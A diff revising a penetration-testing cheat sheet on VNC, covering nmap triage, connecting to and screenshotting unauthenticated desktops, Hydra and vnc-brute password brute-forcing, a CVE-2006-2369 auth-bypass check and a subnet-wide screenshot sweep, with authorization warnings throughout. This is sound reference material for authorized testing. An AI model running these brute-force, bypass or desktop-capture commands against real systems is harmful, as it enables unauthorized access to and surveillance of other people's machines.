@@ -7,20 +7,44 @@ aliases: rfb, vncserver, tightvnc, realvnc, tigervnc
 
 # VNC — quick wins
 
-**When you see it:** 5900/tcp open (RFB protocol banner) — first check if `vnc-info` reports
-`Authentication: None`; if it does, you have an interactive desktop with zero credentials.
+**When you see it:** 5900/tcp open (RFB protocol banner) — `vnc-info`'s reported security
+types tell you what auth is offered. Semantic check: **security type 1** = no auth (an
+interactive desktop with zero credentials); the literal string `Authentication: None` is
+one way the NSE output spells that, but evaluate the full list of offered methods rather
+than grepping for one phrase — RFB 3.7/3.8 negotiate and may advertise several.
 
-> Authorized testing only. All techniques below are read/observe-only unless otherwise
-> noted. No ✏️ actions here — VNC access is inherently interactive, so any keyboard/mouse
-> input on the target constitutes a write action requiring explicit authorization.
+> Authorized testing only. `enum-vnc.sh` itself is read-only and makes **no** password
+> attempts or automatic viewer connections ([enum-vnc.sh L4-5](../aranumtoolkit/network/enum-vnc.sh)).
+> The Hydra / `vnc-brute` / `realvnc-auth-bypass` follow-ups below are **active**
+> authentication attempts (or auth bypasses); they require explicit written authorization
+> and a check of lockout policy. Any keyboard/mouse input on a connected desktop is a
+> write action regardless of how auth was reached.
+
+### After aranum runs — read the artefacts first
+Decision gate before any follow-up probe:
+1. Open `$OUT/nmap-vnc.nmap` — the full NSE result (`vnc-info`, `vnc-title`,
+   `realvnc-auth-bypass`) for every port the dispatcher covered.
+2. If `$OUT/_realvnc_bypass.txt` exists, CVE-2006-2369 was detected — **obtain explicit
+   authorization before connecting**; the bypass gives an uncredentialed desktop.
+3. Read `$OUT/<ip>/banner_<port>.txt` for the raw RFB banner on any port the Nmap pass
+   did not touch (see the port-coverage caveat below).
+4. Branch: no-auth path → screenshot before any interaction; bypass confirmed → authorize
+   then validate; password-protected → check lockout policy before credential testing.
 
 ## Triage (read-only)
 ```sh
 nmap -sV --script vnc-info,realvnc-auth-bypass,vnc-title -p 5900-5906 H
-# vnc-info: shows RFB version + offered security types (None = no auth)
+# vnc-info: shows RFB version + offered security types (security type 1 = no auth)
 # realvnc-auth-bypass: probes CVE-2006-2369
 # vnc-title: grabs the desktop window title (OS/hostname hint)
 ```
+
+> **Dispatcher port coverage caveat.** `enum-vnc.sh`'s Nmap pass is **fixed** to
+> 5800, 5900, 5901, 5902 ([enum-vnc.sh L17](../aranumtoolkit/network/enum-vnc.sh)); other
+> ports supplied with `--port` receive only the raw `nc` banner probe. If your target
+> exposes VNC on 5903–5906 or 5801–5806 (TightVNC/noVNC multi-display), rerun
+> `vnc-info,vnc-title,realvnc-auth-bypass` manually against those ports — the dispatcher
+> did not score them for auth type or CVE-2006-2369.
 
 ## Quick wins
 
@@ -29,17 +53,21 @@ nmap -sV --script vnc-info,realvnc-auth-bypass,vnc-title -p 5900-5906 H
 vncviewer H::5900                                  # interactive session, no password
 vncsnapshot -allowblank H:0 recon.jpg             # headless screenshot, no password
 ```
-*Why:* when the server offers security type `None` (type 1), any client can connect.
-`vnc-info` output showing `Authentication: None` is the signal.
+*Why:* when the server offers security type 1 (no auth), any client can connect.
+`vnc-info` lists all offered security types — type 1 in the list is the signal, regardless
+of how the NSE output spells it in a given nmap version.
 
 ### Brute-force weak password (VNC auth, type 2)
 ```sh
 hydra -P /usr/share/wordlists/rockyou.txt vnc://H
 nmap -p 5900 --script vnc-brute --script-args passdb=/usr/share/wordlists/rockyou.txt H
 ```
-*Why:* VNC uses DES with a fixed key to challenge/response a password; many deployments
-leave the default (`password`, `admin`, `1234`) or a short password hydra can recover in
-minutes.
+*Why:* VNC Authentication (security type 2) uses a 16-byte random challenge encrypted with
+DES, keyed by the **password itself** (padded/truncated to 8 bytes with a reversed bit
+order). That's a password-derived key, not a fixed one — but many deployments leave the
+default (`password`, `admin`, `1234`) or a short password hydra can recover in minutes.
+(The fixed/known DES key is a different mechanism — it obfuscates *stored* password files
+on disk; see "Decrypt a captured stored VNC password" below.)
 
 ### CVE-2006-2369 — RealVNC auth bypass
 ```sh
@@ -63,11 +91,14 @@ reverses it instantly.
 
 ### Headless screenshot sweep (no-auth hosts across subnet)
 ```sh
-nmap -sV -p 5900 --script vnc-info H/24 -oG - | grep "Authentication: None"
+# Parse hosts whose vnc-info advertises security type 1 — don't rely on one literal spelling.
+nmap -sV -p 5900 --script vnc-info H/24 -oN vnc-sweep.nmap
+awk '/^Nmap scan report/{h=$NF} /vnc-info:/,/^[^|]/ {if ($0 ~ /None|Type:[[:space:]]*1\b/) print h}' vnc-sweep.nmap | sort -u
 vncsnapshot -allowblank VULN_HOST:0 VULN_HOST.jpg
 ```
-*Why:* `vnc-info` exposes auth type in grepable output; combine with `vncsnapshot` to
-capture the desktop of every no-auth VNC on the segment for a quick recon summary.
+*Why:* `vnc-info` exposes offered security types in its multi-line output; filter on
+security type 1 (which NSE labels variously — `None`, `Type: 1`) to find every
+no-auth VNC on the segment, then combine with `vncsnapshot` for a quick recon summary.
 
 ## aranum helpers
 - `aranumtoolkit/network/enum-vnc.sh` — dispatcher that produced this finding (version
